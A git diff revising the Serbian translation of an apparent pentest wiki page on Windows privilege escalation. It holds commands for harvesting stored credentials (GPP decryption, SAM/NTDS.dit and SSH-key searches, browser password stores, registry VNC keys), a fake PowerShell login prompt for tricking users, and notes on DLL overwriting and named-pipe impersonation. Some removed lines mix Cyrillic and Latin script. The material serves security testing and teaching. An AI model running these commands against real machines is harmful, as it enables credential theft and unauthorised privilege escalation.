 #To decrypt these passwords you can decrypt it using
 gpp-decrypt j1Uyj3Vx8TY9LtLZil2uAuZkFQA/4latT76ZwgdHdhw
 ```
 
-Korišćenje alata crackmapexec za dobijanje lozinki:
+Korišćenje alata crackmapexec za pribavljanje lozinki:
 
 ```bash
 crackmapexec smb 10.10.10.10 -u username -p pwd -M gpp_autologin
 ```
 
-### IIS Web Config
+### <span class="translation-source-anchor" id="iis-web-config"></span>IIS veb-konfiguracija
 
 ```bash
 Get-Childitem –Path C:\inetpub\ -Include web.config -File -Recurse -ErrorAction SilentlyContinue
@@ -1815,7 +1815,7 @@ Get-Childitem –Path C:\inetpub\ -Include web.config -File -Recurse -ErrorActio
 Get-Childitem –Path C:\xampp\ -Include web.config -File -Recurse -ErrorAction SilentlyContinue
 ```
 
-Primer web.config datoteke sa podacima za prijavu:
+Primer datoteke web.config sa akreditivima:
 
 ```xml
 <authentication mode="Forms">
@@ -1827,18 +1827,18 @@ Primer web.config datoteke sa podacima za prijavu:
 </authentication>
 ```
 
-### Backup arhive u IIS webroot-u
+### <span class="translation-source-anchor" id="backup-arhive-u-iis-webroot-u"></span><span class="translation-source-anchor" id="backup-archives-in-an-iis-webroot"></span>Rezervne arhive u IIS webroot direktorijumu
 
-Stara ZIP rezervna kopija postavljena direktno u webroot koji se poslužuje može otkriti prethodne konfiguracione datoteke i ponovo upotrebljive akreditive. Proverite konfigurisanu fizičku putanju sajta i da li je arhiva zaista dostupna preko HTTP-a pre nego što je smatrate izloženošću. Podrazumevana putanja `C:\inetpub\wwwroot` je samo moguća lokacija. Brza lokalna inventura može da izlista nazive i veličine bez otvaranja arhiva:
+Stara ZIP rezervna kopija smeštena direktno u webroot direktorijum iz kog se poslužuju datoteke može otkriti ranije konfiguracione datoteke i akreditive koji se mogu ponovo koristiti. Proverite podešenu fizičku putanju sajta i da li je arhiva zaista dostupna preko HTTP-a pre nego što je smatrate izloženom. Podrazumevana putanja `C:\inetpub\wwwroot` samo je mogući kandidat. Brz lokalni pregled može da prikaže nazive i veličine bez otvaranja arhiva:
 
 ```powershell
 Get-ChildItem -LiteralPath 'C:\inetpub\wwwroot' -File -Filter '*.zip' -ErrorAction SilentlyContinue |
   Where-Object Name -Match 'backup' | Select-Object Name, Length
 ```
 
-Naziv arhive ne dokazuje da ona sadrži tajnu niti da pronađeni akreditiv omogućava viši nivo privilegija.
+Naziv arhive ne dokazuje da ona sadrži tajnu niti da pronađeni akreditiv daje viša ovlašćenja.
 
-### OpenVPN akreditivi
+### <span class="translation-source-anchor" id="openvpn-credentials"></span>OpenVPN akreditivi
 
 ```csharp
 Add-Type -AssemblyName System.Security
@@ -1860,7 +1860,7 @@ foreach ($item in $items)
 }
 ```
 
-### Evidencije
+### <span class="translation-source-anchor" id="logs"></span>Evidencije
 
 ```bash
 # IIS
@@ -1870,9 +1870,9 @@ C:\inetpub\logs\LogFiles\*
 Get-Childitem –Path C:\ -Include access.log,error.log -File -Recurse -ErrorAction SilentlyContinue
 ```
 
-### Zatražite pristupne podatke
+### <span class="translation-source-anchor" id="zatražite-pristupne-podatke"></span><span class="translation-source-anchor" id="ask-for-credentials"></span>Zatražite akreditive
 
-Uvek možete **da zatražite od korisnika da unese svoje pristupne podatke ili čak pristupne podatke drugog korisnika** ako mislite da ih zna (imajte na umu da je direktno **traženje** od klijenta **pristupnih podataka** zaista **rizično**):
+Uvek možete **zatražiti od korisnika da unese svoje akreditive ili čak akreditive drugog korisnika** ako mislite da ih možda zna (imajte na umu da je direktno **traženje** **akreditiva** od klijenta zaista **rizično**):
 
 ```bash
 $cred = $host.ui.promptforcredential('Failed Authentication','',[Environment]::UserDomainName+'\'+[Environment]::UserName,[Environment]::UserDomainName); $cred.getnetworkcredential().password
@@ -1882,9 +1882,9 @@ $cred = $host.ui.promptforcredential('Failed Authentication','',[Environment]::U
 $cred.GetNetworkCredential() | fl
 ```
 
-### **Mogući nazivi datoteka koji sadrže pristupne podatke**
+### <span class="translation-source-anchor" id="mogući-nazivi-datoteka-koji-sadrže-pristupne-podatke"></span><span class="translation-source-anchor" id="possible-filenames-containing-credentials"></span>**Mogući nazivi datoteka koje sadrže akreditive**
 
-Poznate datoteke koje su nekada sadržale **lozinke** u **običnom tekstu** ili formatu **Base64**
+Poznate datoteke koje su nekada sadržale **lozinke** u **običnom tekstu** ili u formatu **Base64**
 
 ```bash
 $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history
@@ -1951,7 +1951,7 @@ TypedURLs       #IE
 %USERPROFILE%\LocalS~1\Tempor~1\Content.IE5\index.dat
 ```
 
-#### Varijanta liste naziva datoteka bez ekstenzije Password Safe
+#### <span class="translation-source-anchor" id="varijanta-liste-naziva-datoteka-bez-ekstenzije-password-safe"></span><span class="translation-source-anchor" id="filename-list-variant-without-the-password-safe-extension"></span>Varijanta sa listom naziva datoteka bez ekstenzije Password Safe
 
 ```bash
 $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history
@@ -2017,9 +2017,9 @@ TypedURLs       #IE
 %USERPROFILE%\LocalS~1\Tempor~1\Content.IE5\index.dat
 ```
 
-Password Safe v3 baze podataka obično koriste ekstenziju `.psafe3`. Datoteku čije se ime podudara tretirajte kao mogući šifrovani trezor; samo njeno postojanje ne znači da možete da je pročitate, otključate ili upotrebite bilo koje sačuvane akreditive. Prilikom provere mesta na kojima se takve datoteke čuvaju, pregledajte dostupne korisničke profile i konfigurisane korene deljenih datoteka.
+Baze podataka Password Safe v3 često koriste ekstenziju `.psafe3`. Naziv datoteke koji se podudara s tim obrascem smatrajte mogućim tragom da je reč o šifrovanom trezoru; njeno prisustvo ne znači da možete da je pročitate, otključate ili upotrebite bilo koje sačuvane akreditive. Pri proveri lokacija na kojima se takve datoteke čuvaju pregledajte dostupne korisničke profile i konfigurisane korenske direktorijume za deljenje datoteka.
 
-Čitljiva KeePass `.kdbx` datoteka takođe je samo trag koji ukazuje na mogući šifrovani trezor. Za njeno otključavanje potrebni su stvarna glavna lozinka i svi konfigurisani faktori, poput datoteke ključa ili naloga. Ako ovlašćena provera pronađe par LM:NT hash vrednosti u nekom unosu, proverite navedeni nalog i da li je NT hash aktuelan i prihvaćen na NTLM servisu ciljnog sistema pre nego što razmotrite [pass-the-hash](../ntlm/README.md#pass-the-hash). Unos u trezoru sam po sebi ne daje Administrator ili SYSTEM prava; moraju biti ispunjeni i uslovi za udaljeni pristup servisu, prava naloga i svaki zaseban korak za izvršavanje servisa. U popisu treba navesti putanju do trezora i da li je čitljiv, a ne ispisivati bazu podataka ili sačuvane akreditive.
+Dostupna KeePass `.kdbx` takođe je samo trag koji upućuje na šifrovani trezor. Za njeno otključavanje potrebni su stvarna glavna lozinka i svi konfigurisani faktori, poput datoteke ključa ili faktora naloga. Ako se tokom ovlašćene provere u nekom zapisu pronađe par LM:NT heševa, proverite navedeni nalog i da li je NT heš aktuelan i da li ga ciljna NTLM usluga prihvata pre nego što razmotrite [pass-the-hash](../ntlm/README.md#pass-the-hash). Zapis u trezoru sam po sebi ne daje prava Administrator ili SYSTEM; moraju biti ispunjeni i uslovi za pristup udaljenoj usluzi, prava naloga i svaki zaseban korak za izvršavanje preko usluge. U inventaru treba navesti putanju do trezora i da li je čitljiv, a ne ispisivati bazu podataka ili sačuvane akreditive.
 
 Pretražite sve predložene datoteke:
 
@@ -2028,7 +2028,7 @@ cd C:\
 dir /s/b /A:-D RDCMan.settings == *.rdg == *_history* == httpd.conf == .htpasswd == .gitconfig == .git-credentials == Dockerfile == docker-compose.yml == access_tokens.db == accessTokens.json == azureProfile.json == appcmd.exe == scclient.exe == *.gpg$ == *.pgp$ == *config*.php == elasticsearch.y*ml == kibana.y*ml == *.p12$ == *.cer$ == known_hosts == *id_rsa* == *id_dsa* == *.ovpn == tomcat-users.xml == web.config == *.kdbx == *.psafe3 == KeePass.config == Ntds.dit == SAM == SYSTEM == security == software == FreeSSHDservice.ini == sysprep.inf == sysprep.xml == *vnc*.ini == *vnc*.c*nf* == *vnc*.txt == *vnc*.xml == php.ini == https.conf == https-xampp.conf == my.ini == my.cnf == access.log == error.log == server.xml == ConsoleHost_history.txt == pagefile.sys == NetSetup.log == iis6.log == AppEvent.Evt == SecEvent.Evt == default.sav == security.sav == software.sav == system.sav == ntuser.dat == index.dat == bash.exe == wsl.exe 2>nul | findstr /v ".dll"
 ```
 
-#### Varijanta komande za pretragu bez dodatka Password Safe
+#### <span class="translation-source-anchor" id="varijanta-komande-za-pretragu-bez-dodatka-password-safe"></span><span class="translation-source-anchor" id="search-command-variant-without-the-password-safe-extension"></span>Varijanta komande za pretragu bez ekstenzije Password Safe
 
 ```
 cd C:\
@@ -2039,21 +2039,21 @@ dir /s/b /A:-D RDCMan.settings == *.rdg == *_history* == httpd.conf == .htpasswd
 Get-Childitem –Path C:\ -Include *unattend*,*sysprep* -File -Recurse -ErrorAction SilentlyContinue | where {($_.Name -like "*.xml" -or $_.Name -like "*.txt" -or $_.Name -like "*.ini")}
 ```
 
-### Akreditivi u korpi za otpatke
+### <span class="translation-source-anchor" id="akreditivi-u-korpi-za-otpatke"></span><span class="translation-source-anchor" id="credentials-in-the-recyclebin"></span>Akreditivi u RecycleBin-u
 
-Takođe proverite korpu za otpatke i potražite akreditive u njoj.
+Proverite i Korpu za otpatke da biste u njoj potražili akreditive.
 
-Proverite dostupne unose korpe za otpatke da biste pronašli obrisane rezervne kopije i arhive konfiguracije, kao i datoteke čiji nazivi izričito pominju akreditive. Korisna `.7z`, `.zip` ili `.rar` rezervna kopija može biti stara nekoliko meseci i imati uobičajen naziv. Windows čuva originalnu putanju i vreme brisanja u `$I` zapisu, a obrisanu datoteku kao odgovarajući `$R` unos; pregledajte metapodatke i proverite da li trenutni identitet ima dozvolu za čitanje pre otvaranja arhive. Vidljivost zavisi od volumena, SID-a korisnika i dozvola za datoteke, tako da prazan spisak ne dokazuje da ne postoji nijedna rezervna kopija koju je moguće oporaviti. Naziv arhive tretirajte kao razlog za proveru, a ne kao dokaz da sadrži ispravnu tajnu.
+Pregledajte dostupne stavke Korpe za otpatke u potrazi za obrisanim rezervnim kopijama i arhivama konfiguracije, kao i datotekama čiji nazivi izričito pominju akreditive. Korisna rezervna kopija tipa `.7z`, `.zip` ili `.rar` može biti stara mesecima i imati sasvim običan naziv datoteke. Windows čuva prvobitnu putanju i vreme brisanja u zapisu `$I`, a obrisanu datoteku kao odgovarajuću stavku `$R`; pre otvaranja arhive proverite metapodatke i pravo čitanja trenutnog identiteta. Vidljivost zavisi od volumena, korisničkog SID-a i dozvola za datoteke, pa prazan spisak ne dokazuje da ne postoji rezervna kopija koja se može oporaviti. Naziv arhive smatrajte razlogom za proveru, a ne dokazom da ona sadrži važeću tajnu.
 
-Dostupna obrisana `.pfx` datoteka može biti i trag za **code-signing**. Ako sadrži dostupan privatni ključ, ključem se može potpisati izmenjena PowerShell skripta; [PowerShell zahteva sertifikat za code-signing sa privatnim ključem](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/set-authenticodesignature), a [pravila izdavača u AppLocker-u proveravaju identitet potpisnika i opseg pravila](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/understanding-the-publisher-rule-condition-in-applocker). Izvršavanje između naloga zahteva da trenutni identitet može da izmeni tačno određenu skriptu, da efektivno pravilo prihvata njen potpis za tu skriptu i ciljni nalog i da zakazani zadatak ili drugi proces sa višim privilegijama zaista pokreće skriptu. Sam naziv `.pfx` datoteke, predmet sertifikata ili skripta sa dozvolom za pisanje ne dokazuju da je ovaj lanac uspostavljen. Pregledajte metapodatke, ACL-ove, smernice i zakazanu komandu pre otvaranja materijala sa privatnim ključem ili pokretanja zadatka.
+Dostupna obrisana stavka `.pfx` može biti i trag povezan sa **potpisivanjem koda**. Ako sadrži dostupan privatni ključ, taj ključ može da potpiše izmenjenu PowerShell skriptu; [PowerShell zahteva sertifikat za potpisivanje koda sa privatnim ključem](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/set-authenticodesignature), a [AppLocker pravila za izdavače proveravaju identitet potpisnika i opseg pravila](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/understanding-the-publisher-rule-condition-in-applocker). Izvršavanje pod drugim nalogom zahteva da trenutni identitet može da izmeni upravo tu skriptu, da važeće pravilo prihvata dobijeni potpis za skriptu i ciljni nalog i da je planirani zadatak ili drugi proces sa višim privilegijama zaista pokreće. Sam naziv datoteke `.pfx`, subjekt sertifikata ili skripta u koju se može pisati ne potvrđuju da je ceo lanac moguć. Pre otvaranja materijala privatnog ključa ili pokretanja zadatka proverite metapodatke, ACL-ove, pravila i planiranu komandu.
 
-Takođe proverite dostupne baze podataka profila klijenata za razmenu poruka, beleške i primljene datoteke da biste potražili tragove akreditiva. Izvoz BitLocker ključa za oporavak može biti sačuvan kao HTML ili TXT datoteka, ponekad i unutar imenovane rezervne arhive. Takav materijal može omogućiti pristup zasebnom šifrovanom volumenu koji sadrži starije rezervne kopije; proveravajte volumen i arhivu samo ako imate ovlašćenje za pristup. Ako rezervna kopija sadrži `NTDS.dit`, oporavak domenских akreditiva van mreže zahteva i odgovarajuće `SYSTEM` hive, kao što je opisano u [proceduri za rezervne kopije i privilegovane grupe](../active-directory-methodology/privileged-groups-and-token-privileges.md). Nazivi datoteka i zaključan volumen sami po sebi ne dokazuju da postoji upotrebljiv ključ za oporavak ili rezervna kopija domena.
+Pregledajte i dostupne baze podataka profila klijenata za razmenu poruka, beleške i primljene datoteke u potrazi za tragovima o akreditivima. Izvezeni BitLocker ključ za oporavak može biti sačuvan kao HTML ili TXT, ponekad unutar imenovane arhive rezervne kopije. Takav materijal može omogućiti pristup zasebnom šifrovanom volumenu sa podacima koji sadrži starije rezervne kopije; pregledajte volumen i arhivu samo kada imate ovlašćenje za pristup. Ako rezervna kopija sadrži `NTDS.dit`, za oporavak domenskih akreditiva van sistema potrebna je i odgovarajuća košnica registra `SYSTEM`, kao što je opisano u [postupku za rezervne kopije i privilegovane grupe](../active-directory-methodology/privileged-groups-and-token-privileges.md). Sami nazivi datoteka i zaključan volumen ne potvrđuju da postoje upotrebljiv ključ za oporavak ili rezervna kopija domena.
 
-Za **oporavak lozinki** sačuvanih u nekoliko programa možete da koristite: [http://www.nirsoft.net/password_recovery_tools.html](http://www.nirsoft.net/password_recovery_tools.html)
+Za **oporavak lozinki** sačuvanih u više programa možete koristiti: [http://www.nirsoft.net/password_recovery_tools.html](http://www.nirsoft.net/password_recovery_tools.html)
 
-### Unutar registra
+### <span class="translation-source-anchor" id="inside-the-registry"></span>Unutar registra
 
-**Drugi mogući ključevi registra sa akreditivima**
+**Drugi mogući ključevi registra koji sadrže akreditive**
 
 ```bash
 reg query "HKCU\Software\ORL\WinVNC3\Password"
@@ -2062,47 +2062,47 @@ reg query "HKCU\Software\TightVNC\Server"
 reg query "HKCU\Software\OpenSSH\Agent\Key"
 ```
 
-[**Izdvajanje openssh ključeva iz registra.**](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)
+[**Izvucite openssh ključeve iz registra.**](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)
 
-### Istorija pregledača
+### <span class="translation-source-anchor" id="browsers-history"></span>Istorija pregledača
 
-Treba da proverite baze podataka u kojima se čuvaju lozinke iz pregledača **Chrome ili Firefox**.\
-Treba da proverite baze podataka u kojima se čuvaju lozinke iz pregledača **Chrome, Edge ili Firefox**.\
-Proverite i istoriju, obeleživače i omiljene stavke u pregledačima, jer se tamo možda čuvaju neke **lozinke**.
+Proverite da li postoje baze podataka u kojima se čuvaju lozinke iz **Chrome-a ili Firefox-a**.\
+Proverite da li postoje baze podataka u kojima se čuvaju lozinke iz **Chrome-a, Edge-a ili Firefox-a**.\
+Proverite i istoriju, obeleživače i omiljene stranice u pregledačima, jer se možda tamo **čuvaju lozinke**.
 
-Za uobičajeni profil **Default** pregledača Edge trenutnog korisnika, `Login Data` se nalazi u `%LOCALAPPDATA%\Microsoft\Edge\User Data\Default`, dok se `Local State` nalazi u nadređenom direktorijumu `User Data`. [Microsoft dokumentuje podrazumevanu lokaciju profila](https://learn.microsoft.com/en-us/deployedge/edge-learnmore-create-user-directory-vars); drugi profil ili smernica `UserDataDir` mogu da je promene. Prisustvo datoteke samo ukazuje na moguću lokaciju sačuvanih kredencijala: proverite da li su datoteke čitljive, da li je dostupan DPAPI kontekst odgovarajućeg korisnika ili drugi ovlašćeni materijal za ključeve i da li sačavljena prijava pripada nalogu sa višim privilegijama. Samo nabrajanje putanja ne mora da otvara bazu podataka niti da ispisuje dešifrovane lozinke.
+Za konvencionalni **Default** profil trenutnog korisnika u Edge-u, `Login Data` nalazi se ispod `%LOCALAPPDATA%\Microsoft\Edge\User Data\Default`, dok je `Local State` u njegovom nadređenom direktorijumu `User Data`. [Microsoft dokumentuje lokaciju podrazumevanog profila](https://learn.microsoft.com/en-us/deployedge/edge-learnmore-create-user-directory-vars); drugi profil ili politika `UserDataDir` mogu je promeniti. Samo postojanje datoteka predstavlja trag ka skladištu akreditiva: potvrdite da su datoteke čitljive, da je dostupan DPAPI kontekst odgovarajućeg korisnika ili drugi odobreni materijal za ključeve i da li sačuvana prijava pripada nalogu sa višim privilegijama. Za nabrajanje putanja nije neophodno otvarati bazu podataka niti ispisivati dešifrovane lozinke.
 
-Za Firefox, [Mozilla dokumentuje](https://support.mozilla.org/en-US/kb/recovering-important-data-from-an-old-profile) da su `key4.db` i `logins.json` u profilu povezane datoteke za ključeve i šifrovane prijave. Njihovo prisustvo samo ukazuje na moguću lokaciju: proverite да ли су обе датотеке читљиве, да ли постоје сачувани уноси и да ли лозинка Primary Password штити кључ пре него што закључите да су креденцијали употребљиви. Ако опорављени креденцијал припада доменском налогу, засебно проверите ефективна права тог налога за контролу групе и права групе за [читање или дешифровање LAPS лозинке](../active-directory-methodology/laps.md); артефакти прегледача сами по себи не доказују пут до администраторских привилегија.
+Za Firefox, [Mozilla dokumentuje](https://support.mozilla.org/en-US/kb/recovering-important-data-from-an-old-profile) da su `key4.db` i `logins.json` u profilu uparene datoteke za ključ i šifrovane prijave. Njihovo postojanje je samo trag: pre nego što zaključite da su akreditivi upotrebljivi, proverite da li su obe datoteke čitljive, da li postoje sačuvani unosi i da li Primary Password štiti ključ. Ako oporavljeni akreditiv pripada domenskom nalogu, zasebno proverite efektivna prava tog naloga za kontrolu grupe i [prava za čitanje ili dešifrovanje LAPS lozinke](../active-directory-methodology/laps.md); sami artefakti pregledača ne potvrđuju put do administratorskih privilegija.
 
-Алатке за издвајање лозинки из прегледача:
+Alati za izvlačenje lozinki iz pregledača:
 
 - Mimikatz: `dpapi::chrome`
 - [**SharpWeb**](https://github.com/djhohnstein/SharpWeb)
 - [**SharpChromium**](https://github.com/djhohnstein/SharpChromium)
 - [**SharpDPAPI**](https://github.com/GhostPack/SharpDPAPI)
 
-### **COM DLL Overwriting**
+### <span class="translation-source-anchor" id="com-dll-overwriting"></span>**Prepisivanje COM DLL-ova**
 
-**Component Object Model (COM)** је технологија уграђена у оперативни систем Windows која омогућава **међусобну комуникацију** софтверских компоненти написаних на различитим језицима. Свака COM компонента је **идентификована помоћу class ID (CLSID)**, а свака компонента пружа функционалност преко једног или више интерфејса, идентификованих помоћу interface ID (IID).
+**Component Object Model (COM)** je tehnologija ugrađena u operativni sistem Windows koja omogućava **međusobnu komunikaciju** softverskih komponenti napisanih na različitim jezicima. Svaka COM komponenta je **identifikovana ID-om klase (CLSID)**, a funkcionalnost izlaže kroz jedan ili više interfejsa, identifikovanih ID-ovima interfejsa (IID).
 
-COM класе и интерфејси дефинисани су у регистру под **HKEY\CLASSES\ROOT\CLSID** и **HKEY\CLASSES\ROOT\Interface**, редом. Овај регистар се креира спајањем **HKEY\LOCAL\MACHINE\Software\Classes** + **HKEY\CURRENT\USER\Software\Classes** = **HKEY\CLASSES\ROOT.**
+COM klase i interfejsi definisani su u registru, pod **HKEY\CLASSES\ROOT\CLSID** i **HKEY\CLASSES\ROOT\Interface**, tim redom. Ovaj registar nastaje spajanjem **HKEY\LOCAL\MACHINE\Software\Classes** + **HKEY\CURRENT\USER\Software\Classes** = **HKEY\CLASSES\ROOT.**
 
-Унутар CLSID-ова овог регистра можете пронаћи подређени кључ регистра **InProcServer32**, који садржи **подразумевану вредност** која упућује на **DLL** и вредност под називом **ThreadingModel**, чије вредности могу бити **Apartment** (једнонитни), **Free** (вишенитни), **Both** (једнонитни или вишенитни) или **Neutral** (независан од нити).
+Unutar CLSID-ova u ovom registru nalazi se podređeni ključ **InProcServer32**, koji sadrži **podrazumevanu vrednost** koja upućuje na **DLL** i vrednost nazvanu **ThreadingModel**, koja može biti **Apartment** (jedna nit), **Free** (više niti), **Both** (jedna ili više niti) ili **Neutral** (nezavisno od niti).
 
-![Istorija pregledača - COM DLL Overwriting: Unutar CLSID-ova ovog registra možete pronaći podređeni ključ registra InProcServer32, koji sadrži podrazumevanu vrednost koja upućuje na DLL i vrednost...](<../../images/image (729).png>)
+![Istorija pregledača - prepisivanje COM DLL-ova: Unutar CLSID-ova u ovom registru nalazi se podređeni ključ InProcServer32, koji sadrži podrazumevanu vrednost koja upućuje na DLL i vrednost...](<../../images/image (729).png>)
 
-У основи, ако можете да **препишете било коју од DLL датотека** које ће бити извршене, могли бисте да **повећате привилегије** ако ту DLL датотеку извршава други корисник.
+U suštini, ako možete da **prepišete bilo koji od DLL-ova** koji će biti izvršeni, mogli biste da **povećate privilegije** ako taj DLL bude izvršio drugi korisnik.
 
-Да бисте сазнали како нападачи користе COM Hijacking као механизам за постојаност, погледајте:
+Da biste saznali kako napadači koriste COM Hijacking kao mehanizam za održavanje pristupa, pogledajte:
 
 
 {{#ref}}
 com-hijacking.md
 {{#endref}}
 
-### **Општа претрага лозинки у датотекама и регистру**
+### <span class="translation-source-anchor" id="општа-претрага-лозинки-у-датотекама-и-регистру"></span><span class="translation-source-anchor" id="generic-password-search-in-files-and-registry"></span>**Opšta pretraga lozinki u datotekama i registru**
 
-**Претрага садржаја датотека**
+**Pretraga sadržaja datoteka**
 
 ```bash
 cd C:\ & findstr /SI /M "password" *.xml *.ini *.txt
@@ -2110,7 +2110,7 @@ findstr /si password *.xml *.ini *.txt *.config
 findstr /spin "password" *.*
 ```
 
-**Potražite datoteku sa određenim imenom**
+**Pretraga datoteke sa određenim imenom**
 
 ```bash
 dir /S /B *pass*.txt == *pass*.xml == *pass*.ini == *cred* == *vnc* == *.config*
@@ -2118,7 +2118,7 @@ where /R C:\ user.txt
 where /R C:\ *.ini
 ```
 
-**Pretražite registar u potrazi za nazivima ključeva i lozinkama**
+**Pretražite registar za nazivima ključeva i lozinkama**
 
 ```bash
 REG QUERY HKLM /F "password" /t REG_SZ /S /K
@@ -2127,13 +2127,13 @@ REG QUERY HKLM /F "password" /t REG_SZ /S /d
 REG QUERY HKCU /F "password" /t REG_SZ /S /d
 ```
 
-### Alatke koje traže lozinke
+### <span class="translation-source-anchor" id="alatke-koje-traže-lozinke"></span><span class="translation-source-anchor" id="tools-that-search-for-passwords"></span>Alati koji traže lozinke
 
-[**MSF-Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **je msf** dodatak koji sam napravio da bi **automatski pokretao svaki Metasploit POST modul koji traži akreditive** na žrtvi.\
-[**Winpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) automatski traži sve datoteke koje sadrže lozinke navedene na ovoj stranici.\
-[**Lazagne**](https://github.com/AlessandroZ/LaZagne) je još jedna odlična alatka za izdvajanje lozinki iz sistema.
+[**MSF-Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **je msf** dodatak. Napravio sam ovaj dodatak da **automatski izvršava svaki metasploit POST modul koji traži akreditive** na sistemu žrtve.\
+[**Winpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) automatski pretražuje sve datoteke koje sadrže lozinke pomenute na ovoj stranici.\
+[**Lazagne**](https://github.com/AlessandroZ/LaZagne) je još jedan odličan alat za izvlačenje lozinki iz sistema.
 
-Alatka [**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) traži **sesije**, **korisnička imena** i **lozinke** za nekoliko alatki koje čuvaju ove podatke u običnom tekstu (PuTTY, WinSCP, FileZilla, SuperPuTTY i RDP)
+Alat [**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) traži **sesije**, **korisnička imena** i **lozinke** koje čuva nekoliko alata koji te podatke čuvaju u nešifrovanom tekstu (PuTTY, WinSCP, FileZilla, SuperPuTTY i RDP).
 
 ```bash
 Import-Module path\to\SessionGopher.ps1;
@@ -2142,30 +2142,30 @@ Invoke-SessionGopher -AllDomain -o
 Invoke-SessionGopher -AllDomain -u domain.com\adm-arvanaghi -p s3cr3tP@ss
 ```
 
-## Leaked Handlers
+## <span class="translation-source-anchor" id="leaked-handlers"></span>Procureli handle-ovi
 
-Zamislite da **proces koji radi kao SYSTEM otvori novi proces** (`OpenProcess()`) sa **punim pristupom**. Isti proces **takođe kreira novi proces** (`CreateProcess()`) **sa niskim privilegijama, koji nasleđuje sve otvorene handle-ove glavnog procesa**.\
-Zatim, ako imate **pun pristup procesu sa niskim privilegijama**, možete preuzeti **otvoreni handle do privilegovanog procesa koji je kreiran** pomoću `OpenProcess()` i **ubaciti shellcode**.\
+Zamislite da **proces koji radi kao SYSTEM otvori novi proces** (`OpenProcess()`) sa **punim pristupom**. Isti proces **takođe kreira novi proces** (`CreateProcess()`) **sa niskim privilegijama, ali koji nasleđuje sve otvorene handle-ove glavnog procesa**.\
+Zatim, ako imate **pun pristup procesu sa niskim privilegijama**, možete preuzeti **otvoreni handle za kreirani privilegovani proces** pomoću `OpenProcess()` i **ubaciti shellcode**.\
 [Pročitajte ovaj primer za više informacija o tome **kako otkriti i iskoristiti ovu ranjivost**.](leaked-handle-exploitation.md)\
-[Pročitajte [**ovu drugu objavu**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/) za detaljnije objašnjenje kako testirati i zloupotrebiti druge otvorene handle-ove procesa i niti nasleđene sa različitim nivoima dozvola (ne samo punim pristupom).](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/).
+[Pročitajte ovaj **drugi članak za potpunije objašnjenje kako testirati i zloupotrebiti više otvorenih handle-ova procesa i niti nasleđenih uz različite nivoe dozvola (ne samo pun pristup)**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/).
 
-## Named Pipe Client Impersonation
+## <span class="translation-source-anchor" id="named-pipe-client-impersonation"></span>Lažno predstavljanje kao klijent imenovane cevi
 
-Segmenti deljene memorije, koji se nazivaju **pipe-ovi**, omogućavaju komunikaciju između procesa i prenos podataka.
+Segmenti deljene memorije, poznati kao **cevi**, omogućavaju komunikaciju između procesa i prenos podataka.
 
-Windows nudi funkciju pod nazivom **Named Pipes**, koja omogućava nepovezanim procesima da dele podatke, čak i preko različitih mreža. Ovo je slično arhitekturi klijent/server, sa ulogama koje se nazivaju **named pipe server** i **named pipe client**.
+Windows pruža funkciju pod nazivom **imenovane cevi**, koja omogućava nepovezanim procesima da dele podatke, čak i preko različitih mreža. To liči na arhitekturu klijent/server, sa ulogama definisanim kao **server imenovane cevi** i **klijent imenovane cevi**.
 
-Kada **klijent** pošalje podatke kroz pipe, **server** koji je podesio pipe može **preuzeti identitet** **klijenta**, pod uslovom da ima potrebna prava **SeImpersonate**. Pronalaženje **privilegovanog procesa** koji komunicira preko pipe-a koji možete imitirati pruža priliku da **dobijete veće privilegije** tako što ćete preuzeti identitet tog procesa kada stupi u interakciju sa pipe-om koji ste uspostavili. Uputstva za izvođenje takvog napada dostupna su [**ovde**](named-pipe-client-impersonation.md) i [**ovde**](#from-high-integrity-to-system).
+Kada **klijent** šalje podatke kroz cev, **server** koji je postavio cev može da **preuzme identitet** **klijenta**, pod uslovom da ima potrebna **SeImpersonate** prava. Ako otkrijete **privilegovani proces** koji komunicira putem cevi koju možete da oponašate, možete da **steknete više privilegije** preuzimanjem identiteta tog procesa čim stupi u interakciju sa cevi koju ste postavili. Uputstva za izvođenje takvog napada možete pronaći [**ovde**](named-pipe-client-impersonation.md) i [**ovde**](#from-high-integrity-to-system).
 
-Takođe, sledeći alat omogućava **presretanje komunikacije preko named pipe-a pomoću alata kao što je burp:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **a ovaj alat omogućava izlistavanje i pregled svih pipe-ova radi pronalaženja privescs** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
+Takođe, sledeći alat omogućava **presretanje komunikacije putem imenovane cevi pomoću alata kao što je burp:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **a ovaj alat omogućava da izlistate i pregledate sve cevi kako biste pronašli načine za eskalaciju privilegija** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
 
-## Telephony tapsrv remote DWORD write to RCE
+## <span class="translation-source-anchor" id="telephony-tapsrv-remote-dword-write-to-rce"></span>Telephony tapsrv: udaljeni DWORD upis koji vodi do RCE-a
 
-Telephony servis (TapiSrv) u režimu servera izlaže `\\pipe\\tapsrv` (MS-TRP). Udaljeni, autentifikovani klijent može zloupotrebiti asinhronu putanju događaja zasnovanu na mailslot-u da pretvori `ClientAttach` u proizvoljan **upis od 4 bajta** u bilo koju postojeću datoteku u koju `NETWORK SERVICE` može da upisuje, a zatim dobije administratorska prava za Telephony i učita proizvoljan DLL kao servis. Kompletan tok:
